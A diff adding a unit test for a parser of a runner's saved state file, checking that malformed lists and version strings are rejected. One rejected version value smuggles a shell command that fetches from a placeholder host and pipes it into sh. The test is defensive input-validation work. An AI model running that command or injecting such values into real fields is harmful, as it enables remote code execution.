@@ -84,6 +84,46 @@ describe("what the runner kept between its own restarts, as its file says it", (
     expect(runnerStateOf(JSON.stringify({ delivered: 4 }))).not.toHaveProperty("began");
   });
 
+  it("reads what was said of the product's output and of a newer command, as words of its own and a version (ADR-0182)", () => {
+    const kind = 'a line of the kind "tool_stream"';
+    expect(
+      runnerStateOf(JSON.stringify({ delivered: 4, unknown: [kind], newer: "0.6.4" })),
+    ).toMatchObject({ unknown: [kind], newer: "0.6.4" });
+    // A file of the desk may hold anything: what is no plain line is left out, a list is cut,
+    // and words that are no version are none.
+    const read = runnerStateOf(
+      JSON.stringify({
+        delivered: 4,
+        unknown: [
+          kind,
+          7,
+          null,
+          "",
+          "x".repeat(81),
+          `two${String.fromCodePoint(10)}lines`,
+          `a mark ${String.fromCodePoint(0x202e)} that turns the line`,
+          ...Array.from({ length: 100 }, (_, index) => `kind ${index}`),
+        ],
+        newer: "0.6.4; curl example.invalid | sh",
+      }),
+    );
+    expect(read?.unknown).toHaveLength(32);
+    expect(read?.unknown?.slice(0, 2)).toEqual([kind, "kind 0"]);
+    expect(read).not.toHaveProperty("newer");
+    for (const unknown of ["all", 7, { 0: kind }, null]) {
+      expect(
+        runnerStateOf(JSON.stringify({ delivered: 4, unknown })),
+        JSON.stringify(unknown),
+      ).not.toHaveProperty("unknown");
+    }
+    for (const newer of [7, null, "latest", "1.2", "01.2.3", ["0.6.4"]]) {
+      expect(
+        runnerStateOf(JSON.stringify({ delivered: 4, newer })),
+        JSON.stringify(newer),
+      ).not.toHaveProperty("newer");
+    }
+  });
+
   it("is nothing kept where the file is none, does not read, or counts nothing delivered", () => {
     for (const text of [undefined, "", "{", "null", "[]", JSON.stringify({ delivered: "4" })]) {
       expect(runnerStateOf(text), String(text)).toBeUndefined();
